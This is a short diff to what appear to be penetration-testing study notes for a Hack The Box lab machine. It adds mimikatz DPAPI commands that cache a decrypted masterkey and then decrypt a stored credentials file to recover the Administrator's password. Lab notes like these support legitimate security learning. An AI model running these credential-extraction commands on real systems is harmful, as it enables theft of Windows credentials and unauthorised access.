@@ -34,5 +34,10 @@ Basics
 Decrypt the masterkey indicating the known user's SID and password
 * `mimikatz # dpapi::masterkey /in:C:\Users\User\Documents\0792c32e-48a5-4fe3-8b43-d93d64590580 /sid:S-1-5-21-953262931-566350628-63446256-1001 /password:4Cc3ssC0ntr0ller`
 
+If everything works as expected, mimikatz should place the decrypted masterkey in cache.
+* `mimikatz # dpapi::cache`
+
+Now we can read the credentials file and extract the Administrator's password.
+* `dpapi::cred /in:D:\OSCP\HTB\101.Access\51AB168BE4BDB3A603DADE4F8CA81290`
 
 
